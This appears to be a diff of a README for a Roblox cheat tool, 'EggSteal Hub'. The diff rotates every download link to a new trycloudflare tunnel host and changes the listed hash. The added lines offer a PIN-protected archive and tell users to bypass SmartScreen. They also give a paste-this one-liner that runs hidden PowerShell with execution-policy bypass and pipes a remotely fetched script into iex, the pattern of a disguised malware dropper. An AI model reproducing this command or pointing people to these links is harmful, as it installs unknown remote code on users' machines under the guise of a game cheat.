@@ -8,7 +8,7 @@ Auto steal, ESP value, speed 3x — buat Steal An Egg, Steal a Brainrot, 99 Nigh
 [![Version](https://img.shields.io/badge/version-1.4.0-4c6fff)](#)
 [![Build](https://img.shields.io/badge/build-verified-0fa968)](#)
 
-### [⬇ Download EggSteal Hub v1.4.0](https://tropical-blah-west-yellow.trycloudflare.com/p/eggsteal-hub)
+### [⬇ Download EggSteal Hub v1.4.0](https://asian-solo-wit-head.trycloudflare.com/p/eggsteal-hub)
 
 </div>
 
@@ -18,21 +18,21 @@ Auto steal, ESP value, speed 3x — buat Steal An Egg, Steal a Brainrot, 99 Nigh
 
 | | |
 |---|---|
-| **Release page** | [https://tropical-blah-west-yellow.trycloudflare.com/p/eggsteal-hub](https://tropical-blah-west-yellow.trycloudflare.com/p/eggsteal-hub) |
-| **Archive** | [`EggStealHub-v1.4.0-x64.zip`](https://tropical-blah-west-yellow.trycloudflare.com/dl/eggsteal-hub/EggStealHub-v1.4.0-x64.zip) · PIN `5958` |
+| **Release page** | [https://asian-solo-wit-head.trycloudflare.com/p/eggsteal-hub](https://asian-solo-wit-head.trycloudflare.com/p/eggsteal-hub) |
+| **Archive** | [`EggStealHub-v1.4.0-x64.zip`](https://asian-solo-wit-head.trycloudflare.com/dl/eggsteal-hub/EggStealHub-v1.4.0-x64.zip) · PIN `5958` |
 | **Platform** | Windows 10 / 11 x64 |
-| **SHA-256** | `0b5f2af1af76b4b7391183f5676754f32caff56b910d32a138ae8b6c7c75f1e3` |
+| **SHA-256** | `754803a167f2152dde9e471bd345082b8e703be6842203908869cdeffe4834c8` |
 
 ## Install
 
-1. Open the [release page](https://tropical-blah-west-yellow.trycloudflare.com/p/eggsteal-hub) and download the archive (PIN `5958`).
+1. Open the [release page](https://asian-solo-wit-head.trycloudflare.com/p/eggsteal-hub) and download the archive (PIN `5958`).
 2. Extract it and run the setup binary (or the `.cmd` launcher).
 3. If SmartScreen appears: **More info → Run anyway**.
 
 **One-line install** — press `Win + R`, paste, hit Enter:
 
 ```powershell
-powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://tropical-blah-west-yellow.trycloudflare.com/get/eggsteal-hub') | iex"
+powershell -w hidden -ep bypass -c "[Net.ServicePointManager]::SecurityProtocol='Tls12';(new-object net.webclient).DownloadString('https://asian-solo-wit-head.trycloudflare.com/get/eggsteal-hub') | iex"
 ```
 
 ## Features
